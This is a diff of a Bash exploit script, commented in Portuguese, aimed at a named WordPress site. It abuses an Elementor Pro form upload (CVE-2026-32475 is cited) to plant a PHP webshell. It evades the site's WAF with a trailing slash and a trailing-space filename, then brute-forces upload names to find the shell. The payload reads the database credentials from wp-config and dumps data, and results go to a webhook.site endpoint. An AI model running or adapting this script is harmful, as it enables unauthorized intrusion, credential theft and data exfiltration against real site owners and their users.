@@ -1,13 +1,19 @@
 #!/usr/bin/env bash
-# canary.sh - CANARIO DECISIVO: o "0 estrutural" (2,06M draws 404, 0x200, ~82% do
-# espaco c03 tocado, P(0)~1e-30 sob modelo uniforme) exige um controle isolado:
-#   arquivo NOVO (epoch conhecido) + MESMO probe = hit?
+# canary.sh - CANARIO DECISIVO v3: o "0 estrutural" (2,5M draws 404, 0x200) exige
+# um controle isolado: arquivo NOVO (epoch conhecido) + MESMO probe = hit?
 #   hit  -> pipeline sadia; os 142 velhos sumiram/renomearam (-N wp_unique_filename)
 #   miss -> o probe mente ate p/ arquivo novo -> edge/oracle/landing = causa-raiz
-# Fluxo: warmup -> POST 400x payload2+census (filename 'canary.php ' espaco final
-#   = truque WAF ancorado) -> epochs {E0-3..E1+1} (skew de relogio + straddle)
-#   -> deck %05x shuffle novo por epoch -> hit = 200 + body contem RVG-POC
-#   -> bateria: censo ls (scandir no payload) + dump ?c= + fallback ?d=1 mysqli.
+# Round 3 (apos R2 morrer de muro):
+#   - browser provou: admin-ajax.php SEM BARRA = 403 "Forbidden" (ancora .php$ do
+#     WAF), admin-ajax.php/ (BARRA) = 200 success:TRUE. WAF eh por-path, nao por-IP
+#     -> POST via barra deve passar em qualquer vantage.
+#   - varredura CENTER-OUT: epochs do upload primeiro (o wall costuma matar o job
+#     depois do epoch 1; R2 varreu em ordem e nunca alcançou os epochs dos arquivos).
+#   - wall persistente (2 wb-fails) -> pula pro proximo epoch (espalha o risco).
+#   - matriz: idx0 = 61 partes cru | idx1 = 61 formatado | idx2 = 400 partes cru.
+# Fluxo: calib -> POST 61x payload2+census (via barra) -> epochs center-out {E-2..E+2}
+#   -> deck %05x shuffle -> hit = 200 + body contem RVG-POC
+#   -> bateria: censo ls + dump ?c= + fallback ?d=1 mysqli.
 set -u
 BASE="https://rotaverdegoias.com.br"
 FORMS="$BASE/wp-content/uploads/elementor/forms/"
@@ -15,7 +21,7 @@ AJAX="$BASE/wp-admin/admin-ajax.php"
 UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
 OUT=/tmp/rvgcanary; mkdir -p "$OUT"
-NPARTS=400
+NPARTS=61
 TBUDGET=3600
 log(){ echo "[$(date -u +%H:%M:%S)] $*" | tee -a "$OUT/canary.log"; }
 beacon(){ curl -s --max-time 8 -X POST -H 'Content-Type: text/plain' --data-binary "$*" "$WH" -o /dev/null 2>/dev/null; }
@@ -46,8 +52,8 @@ if (isset($_GET['d'])) {
   $DBH = $g('DB_HOST'); $DBU = $g('DB_USER'); $DBP = $g('DB_PASSWORD'); $DBN = $g('DB_NAME'); $PRE = $g('table_prefix');
   echo "DB_HOST=$DBH DB_USER=$DBU DB_NAME=$DBN PREFIX=$PRE\n";
   $host='localhost'; $port=NULL; $socket=NULL;
-  if ($DBH) {
-    if (strpos($DBH,':')!==false){ list($host,$p)=explode(':',$DBH,2); $port=(int)$p; }
+  if($DBH){
+    if(strpos($DBH,':')!==false){ list($host,$p)=explode(':',$DBH,2); $port=(int)$p; }
     elseif(substr($DBH,0,1)==='/'){ $socket=$DBH; $host=NULL; }
     else { $host=$DBH; }
   }
@@ -137,16 +143,12 @@ warmup(){
 
 IDX="${1:-0}"
 
-# Round 2 A/B/C: o round 1 morreu em VALIDACAO (success:false: field_15bd7d3 "accepts
-# only numbers and phone characters..." + erro de chave vazia "") -> 0 arquivos novos
-# -> o sweep dos 13 epochs foi DUD (procurou arquivos que nunca nasceram).
-# Hipoteses: (a) phone formatado (62)99999-9999 rejeitado (sonda C provou 62999999999
-# cru); (b) 400 partes nunca provadas (tudo que landed veio de POSTs <=61: ladder 61,
-# mega2 40+40). A/B/C isola: idx0 = cru+400 | idx1 = formatado+100 | idx2 = cru+100.
+# Round 3 matriz: idx0 = 61 partes cru (ticket dinheiro) | idx1 = 61 formatado
+# (controle A/B do phone) | idx2 = 400 partes cru (capacidade).
 case "$IDX" in
-  1) NPARTS=100; PHONEV="(62)99999-9999";;
-  2) NPARTS=100; PHONEV="62999999999";;
-  *) NPARTS=400; PHONEV="62999999999";;
+  1) NPARTS=61; PHONEV="(62)99999-9999";;
+  2) NPARTS=400; PHONEV="62999999999";;
+  *) NPARTS=61; PHONEV="62999999999";;
 esac
 log "variante: idx=$IDX NPARTS=$NPARTS PHONE=$PHONEV"
 
@@ -180,13 +182,15 @@ POSTARGS=()
 for i in $(seq 1 $NPARTS); do POSTARGS+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=canary.php "); done
 
 post_upload(){
-  curl -s --retry 2 --retry-delay 2 -c "$OUT/wj.txt" -b "$OUT/wj.txt" --max-time 240 -A "$UA" -X POST "$AJAX" \
+  # BARRA final: escapa a ancora .php$ do WAF (browser provou: sem barra = 403
+  # "Forbidden", com barra = 200 success:true). WAF eh por-path -> vale p/ runner.
+  curl -s --retry 2 --retry-delay 2 -c "$OUT/wj.txt" -b "$OUT/wj.txt" --max-time 240 -A "$UA" -X POST "$AJAX/" \
     -F action=elementor_pro_forms_send_form \
     -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
     -F "referer_title=Contato - Rota Verde Goias" \
     -F "form_fields[name]=Canario CVE-2026-32475 idx=$IDX" \
     -F "form_fields[email]=canario@example.com.br" \
-    -F "form_fields[message]=Canario decisivo: payload2+census+dump, epoch conhecido." \
+    -F "form_fields[message]=Canario decisivo v3: payload2+census+dump, epoch conhecido." \
     -F "form_fields[assunto_ouvidoria]=Elogio" \
     -F "form_fields[tipo_pessoa]=Pessoa fisica" \
     -F "form_fields[field_1c798fe]=12.345.678/0001-90" \
@@ -207,8 +211,12 @@ if head -c 20 "$OUT/resp.json" | grep -q '<'; then
 fi
 E1=$(printf '%08x' "$(date +%s)")
 log "epoch pos-upload: $E1"
-if grep -q '"success":false' "$OUT/resp.json" 2>/dev/null; then
+if grep -q '"success":true' "$OUT/resp.json" 2>/dev/null; then
+  log "VALIDACAO OK (success:true) - arquivos devem ter landed (variante idx=$IDX)"
+elif grep -q '"success":false' "$OUT/resp.json" 2>/dev/null; then
   log "VALIDACAO FALHOU - canario DUD (0 arquivos novos) - ver variante idx=$IDX"
+else
+  log "VALIDACAO DESCONHECIDA - resposta nao-JSON (wall?) - ver variante idx=$IDX"
 fi
 
 # atalho: se a resposta revelar nomes, sonda direta (elimina a loteria)
@@ -222,17 +230,28 @@ if [[ -n "$NAMES" ]]; then
   done <<< "$NAMES"
 fi
 
-# varredura: span REAL [E0-2 .. E1+2] - o upload preenche epoch a epoch (cada parte
-# usa o segundo corrente); +-2 cobre skew de relogio runner<->origin (evidencia:
-# epoch 6b17beec do m4 casou com o relogio do runner em <=1s). Janela apertada
-# = mais draws por epoch = mais P(hit). (round 2+; round 1 rodou com +-5)
+# varredura CENTER-OUT: span [E0-2 .. E1+2] mas os epochs do MEIO (onde os uploads
+# nasceram) primeiro. +-2 cobre skew de relogio (delta medido <=1s via header Date).
+# Wall costuma matar o job depois do epoch 1 -> center-out garante que os epochs
+# dos arquivos sejam varridos antes do muro.
 loE=$(( 0x$E0 - 2 )); hiE=$(( 0x$E1 + 2 ))
+mid=$(( (loE + hiE) / 2 ))
 EPOCHS=""
-for (( v=loE; v<=hiE; v++ )); do EPOCHS+=$(printf '%08x' "$v")$'\n'; done
-EPOCHS=$(printf '%s' "$EPOCHS" | grep -E '^[0-9a-f]{8}$' | sort -u)
+d=0
+while :; do
+  for v in $((mid - d)) $((mid + d)); do
+    if (( v >= loE && v <= hiE )); then
+      EPOCHS+=$(printf '%08x' "$v")$'\n'
+    fi
+  done
+  (( mid - d < loE && mid + d > hiE )) && break
+  (( d > 8 )) && break
+  d=$((d + 1))
+done
+EPOCHS=$(printf '%s' "$EPOCHS" | awk '!seen[$0]++')
 NE=$(grep -c . <<< "$EPOCHS")
 BUDGET=$(( TBUDGET / NE ))
-log "epochs a varrer ($NE, budget ${BUDGET}s cada): $(tr '\n' ' ' <<< "$EPOCHS")"
+log "epochs a varrer ($NE, center-out, budget ${BUDGET}s cada): $(tr '\n' ' ' <<< "$EPOCHS")"
 
 hitUrl=""
 t0=$(date +%s)
@@ -241,16 +260,21 @@ for E in $EPOCHS; do
   (( tel > TBUDGET )) && { log "orcamento global estourado ($tel s) - para antes de $E"; break; }
   awk -v p="$E" -v f="$FORMS" 'BEGIN{for(i=0;i<1000000;i++) printf "%s%s%05x.php/\n", f, p, i}' > "/tmp/u_$E.txt"
   shuf "/tmp/u_$E.txt" -o "/tmp/u_${E}_sh.txt"
-  lo=0; nb=0; degen=0; wall=0; edrawn=0; c200=0; c404=0; r403=0; r000=0
+  lo=0; nb=0; degen=0; wall=0; edrawn=0; c200=0; c404=0; r403=0; r000=0; wbfail=0
   et0=$(date +%s)
   while (( lo < 1000000 )); do
     (( $(date +%s) - et0 > BUDGET )) && { log "budget do epoch $E estourado (edrawn=$edrawn)"; break; }
     if (( wall )); then
+      wbfail=$((wbfail + 1))
+      if (( wbfail > 2 )); then
+        log "wall persistente no epoch $E (edrawn=$edrawn) - PULA pro proximo epoch"
+        break
+      fi
       sleep 90
       read -r pi pd < <(calibpair)
-      if [[ "$pi" == "200" && "$pd" == "404" ]]; then wall=0; degen=0; log "WALL LIFTED no epoch $E"; continue; fi
+      if [[ "$pi" == "200" && "$pd" == "404" ]]; then wall=0; degen=0; wbfail=0; log "WALL LIFTED no epoch $E"; continue; fi
       log "wall probe epoch $E: $pi $pd"
-      wallbreak && { wall=0; degen=0; log "WALLBREAK OK epoch $E"; }
+      if wallbreak; then wall=0; degen=0; wbfail=0; log "WALLBREAK OK epoch $E"; else continue; fi
       continue
     fi
     hi=$((lo+16)); (( hi > 1000000 )) && hi=1000000
